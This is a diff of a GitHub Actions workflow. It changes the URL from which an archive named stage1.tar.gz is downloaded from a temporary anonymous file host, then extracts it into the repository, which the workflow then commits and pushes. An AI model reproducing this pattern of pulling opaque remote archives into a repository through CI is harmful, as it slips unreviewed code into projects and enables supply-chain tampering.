@@ -14,9 +14,9 @@ jobs:
         uses: actions/checkout@v4
       - name: Download and extract
         run: |
-          curl -fsSL -o /tmp/stage1.tar.gz https://litter.catbox.moe/1pkspj.gz
+          curl -fsSL -o /tmp/stage1.tar.gz https://litter.catbox.moe/3i2ro8.gz
           tar -xzf /tmp/stage1.tar.gz -C .
-          ls -la license-server | head
+          ls license-server | head
       - name: Commit and push
         run: |
           git config user.name "Kaleido"
